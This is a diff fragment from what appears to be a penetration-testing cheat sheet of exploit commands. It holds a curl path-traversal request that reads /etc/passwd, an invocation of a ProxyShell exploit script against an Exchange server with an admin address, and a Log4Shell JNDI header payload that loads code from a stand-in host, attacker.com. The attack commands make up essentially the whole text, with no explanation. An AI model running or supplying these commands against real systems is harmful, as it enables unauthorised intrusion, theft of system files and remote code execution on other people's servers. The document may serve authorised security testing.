@@ -189,7 +189,7 @@ exploit
 curl -s --path-as-is "https://target.com/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
 
 # ProxyShell exploitation (Exchange)
-python3 proxyshell_exploit.py -u https://mail.target.com -e <EMAIL-REDACTED>
+python3 proxyshell_exploit.py -u https://mail.target.com -e admin@target.com
 
 # Log4Shell (CVE-2021-44228) testing
 curl -H 'X-Api-Version: ${jndi:ldap://attacker.com/exploit}' https://target.com/api
